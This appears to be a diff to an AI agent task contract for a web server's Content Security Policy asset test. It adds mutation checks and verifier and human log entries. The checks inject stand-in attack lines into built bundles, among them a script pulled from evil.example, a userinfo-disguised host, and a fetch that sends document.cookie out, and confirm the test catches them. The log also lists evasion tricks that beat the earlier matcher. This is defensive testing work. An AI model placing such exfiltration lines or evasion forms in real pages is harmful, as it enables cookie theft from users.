@@ -6,7 +6,8 @@
     "in": [
       "Extend the check to every asset the page references, stylesheets included, not only .js",
       "Apply the needle list to each fetched asset rather than to the markup alone: data: URIs and remote origins in CSS violate img-src and style-src as surely as in HTML",
-      "Grep the JS bundle for http:// and https:// origins, so a runtime-injected script or a fetch to a third party fails"
+      "Grep the JS bundle for http:// and https:// origins, so a runtime-injected script or a fetch to a third party fails",
+      "Match the equivalence class, not the instance: scheme case, protocol-relative form, userinfo before the host, and a data: URI without a media type are the same violation wearing different syntax"
     ],
     "out": [
       "Executing the page in a real browser engine: that is a heavier dependency than the property needs, and the string checks catch the shapes that matter",
@@ -34,6 +35,30 @@
     {
       "check": "The unmutated page still passes, so the widened check is not simply red",
       "verify": "docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact 2>&1 | grep -q 'test result: ok. 1 passed'"
+    },
+    {
+      "check": "An uppercase scheme is still a remote origin",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"HTTPS://evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+    },
+    {
+      "check": "A protocol-relative URL is still a remote origin",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"//evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+    },
+    {
+      "check": "An allowlisted host used as userinfo does not excuse the real host",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org@telemetry.example/b\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+    },
+    {
+      "check": "An allowlisted origin does not excuse an exfiltrating request to it",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org/collect?d=\\\"+document.cookie);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+    },
+    {
+      "check": "A data: URI with no media type is still a data: URI",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(data:;base64,PHN2Zz48L3N2Zz4=)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+    },
+    {
+      "check": "An uppercase data: URI is still a data: URI",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(DATA:text/html;base64,AAAA)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "Format, lint, tests, harness and task schema still green",
@@ -92,6 +117,18 @@
       "agent": "human",
       "action": "annotated",
       "note": "Criterion added by the owner's orchestrator after the implementer showed the contract did not pin the attack its own why calls 'the one that matters'. Criterion 3 mutates a fetch(), which is a connect-src violation; an implementation that only grepped for fetch(\"http would satisfy it while leaving a runtime-injected script.src undetected. The delivered code catches both because it extracts bare origins, and the implementer verified the injected-script shape itself -- but evidence an implementer volunteers is not a contract. Now it is."
+    },
+    {
+      "ts": "2026-10-24T21:22:34Z",
+      "agent": "verifier",
+      "action": "failed",
+      "note": "All 6 DoD criteria pass, but six live violations still pass the widened check, including the exact shape the task's why names 'the one that matters'. Both matchers are case-sensitive on a scheme that RFC 3986 defines as case-insensitive: HTTPS://evil.example and DATA:text/html are invisible. remote_origins also misses protocol-relative //evil.example and escaped https:\\/\\/evil.example, and stops host extraction at '@', so https://vuejs.org@evil.example resolves to the allowlisted host. The allowlist matches the origin string, not the occurrence, so a real exfil to https://vuejs.org passes. data_uris requires a '/' so data:;base64, passes."
+    },
+    {
+      "ts": "2026-10-24T21:23:57Z",
+      "agent": "human",
+      "action": "annotated",
+      "note": "Six criteria added by the owner's orchestrator after the verifier returned the task. The DoD pinned four concrete violation shapes and all four were caught -- but nothing required a caught shape to stay caught under case, encoding or URL syntax, so the delivery satisfied every criterion while the task's own headline attack still passed. I reproduced it: s.src=\\\"HTTPS://evil.example/t.js\\\" plus fetch to vuejs.org@telemetry.example leaves the test green.\n\nThe verifier drew the distinction that matters and it is recorded here so it is not lost: an origin ASSEMBLED at runtime is genuinely beyond a string check and the scope was right to exclude a browser engine, but these six are written literally in the bundle, fully visible to a check that simply does not look for them. The inherent limit must not shelter the avoidable one.\n\nNote for whoever verifies this family: web/dist is gitignored, so git status cannot detect a mutation left behind in it. Checksum the files."
     }
   ]
 }
